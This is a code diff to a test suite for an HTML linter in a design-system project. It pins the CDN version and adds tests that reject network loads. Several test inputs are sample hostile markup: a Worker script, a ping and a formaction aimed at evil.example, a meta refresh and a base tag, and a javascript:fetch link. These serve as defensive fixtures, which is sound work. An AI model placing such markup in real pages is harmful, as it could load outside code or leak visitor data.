@@ -9,7 +9,9 @@ import { checkGenerated, loadRules } from "../lib/generated.mjs";
 const root = path.resolve(path.dirname(fileURLToPath(import.meta.url)), "../..");
 const rules = await loadRules(root);
 
-const CSS = "https://cdn.jsdelivr.net/gh/idcesares/The-Membrane-Palette@3.0.0/membrane.css";
+const { version } = JSON.parse(await readFile(path.join(root, "package.json"), "utf8"));
+const CDN = `https://cdn.jsdelivr.net/gh/idcesares/The-Membrane-Palette@${version}/`;
+const CSS = `${CDN}membrane.css`;
 const piece = ({ lang = ' lang="en"', idea = '<meta name="membrane-idea" content="A route drawn twice keeps different details.">', head = "", body = "" } = {}) => `<!DOCTYPE html>
 <html${lang}>
 <head>
@@ -52,7 +54,7 @@ test("only Membrane may be loaded over the network", () => {
   fails(piece({ head: '<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter">' }), /network/);
   fails(piece({ head: '<script src="https://cdn.jsdelivr.net/gh/someone/else@1.0.0/x.js"></script>' }), /network/);
   fails(piece({ head: "<style>.a { background-image: url(https://example.com/a.png); }</style>" }), /network/);
-  assert.deepEqual(check(piece({ head: '<script src="https://cdn.jsdelivr.net/gh/idcesares/The-Membrane-Palette@2.2.0/components/membrane.js" defer></script>' })), []);
+  assert.deepEqual(check(piece({ head: `<script src="${CDN}components/membrane.js" defer></script>` })), []);
 });
 
 test("a generated piece transmits nothing", () => {
@@ -76,6 +78,47 @@ test("markup uses only what the components implement", () => {
 
 test("sample content keeps Isaac's name away from offerings", () => {
   fails(piece({ body: "<p>Isaac runs a workshop for teachers.</p>" }), /offering/);
+});
+
+test("static module imports and workers count as network loads", () => {
+  fails(piece({ body: '<script type="module">import confetti from "https://esm.sh/canvas-confetti@1";</script>' }), /network/);
+  fails(piece({ body: '<script type="module">import "https://unpkg.com/x";</script>' }), /network/);
+  fails(piece({ body: "<script type=\"module\">export { a } from 'https://unpkg.com/x';</script>" }), /network/);
+  fails(piece({ body: '<script>new Worker("https://evil.example/w.js");</script>' }), /network/);
+});
+
+test("unquoted and quote-containing attributes are read", () => {
+  fails(piece({ body: '<svg viewBox="0 0 4 4" aria-hidden="true"><rect width="4" height="4" fill=#fff /></svg>' }), /fill/);
+  fails(piece({ body: '<img src=https://evil.example/x.png alt="">' }), /network/);
+  fails(piece({ body: '<img alt="a > b" src="https://evil.example/x.png">' }), /network/);
+  fails(piece({ body: "<button class=\"mp-button\" type=\"button\" onclick=\"if (1 > 0) fetch('/x')\">Go</button>" }), /transmit/);
+  assert.deepEqual(check(piece({ lang: " lang=en" })), []);
+});
+
+test("srcset, base, refresh, ping, formaction and javascript: URLs are checked", () => {
+  fails(piece({ body: '<img src="data:image/png;base64,AA==" srcset="https://evil.example/x.png 2x" alt="">' }), /network/);
+  fails(piece({ head: '<base href="https://evil.example/">' }), /base/);
+  fails(piece({ head: '<meta http-equiv="refresh" content="0;url=https://evil.example/">' }), /refresh/);
+  fails(piece({ body: '<a href="#a" ping="https://evil.example/">A</a>' }), /transmit/);
+  fails(piece({ body: '<form><button class="mp-button" type="submit" formaction="https://evil.example/">Send</button></form>' }), /transmit/);
+  fails(piece({ body: '<a href="javascript:fetch(1)">A</a>' }), /javascript/);
+});
+
+test("single-quoted markup is linted like double-quoted markup", () => {
+  assert.deepEqual(check(piece({ body: "<button class='mp-button' data-variant='secondary' type='button'>Go</button>" })), []);
+  fails(piece({ body: "<div class='mp-nope'></div>" }), /mp-nope/);
+});
+
+test("SVG paint attributes follow the full token contract", () => {
+  fails(piece({ body: '<svg viewBox="0 0 4 4" aria-hidden="true"><rect width="4" height="4" fill="var(--color-terracotta)"/></svg>' }), /primitive/);
+  fails(piece({ body: '<svg viewBox="0 0 4 4" aria-hidden="true"><rect width="4" height="4" fill="var(--nope)"/></svg>' }), /--nope/);
+  assert.deepEqual(check(piece({ body: '<svg viewBox="0 0 4 4" aria-hidden="true"><defs><linearGradient id="g"><stop offset="0" stop-color="var(--color-passage-start)"/></linearGradient></defs><rect width="4" height="4" fill="url(#g)"/></svg>' })), []);
+});
+
+test("the CDN pin must be the version these rules describe", async () => {
+  const other = version === "1.0.0" ? "1.0.1" : "1.0.0";
+  fails(piece({ head: `<script src="https://cdn.jsdelivr.net/gh/idcesares/The-Membrane-Palette@${other}/components/membrane.js" defer></script>` }), /network/);
+  assert.deepEqual(check(piece({ head: `<script src="https://cdn.jsdelivr.net/gh/idcesares/The-Membrane-Palette@${version}/components/membrane.js" defer></script>` })), []);
 });
 
 test("the starter and the specimen pass", async () => {
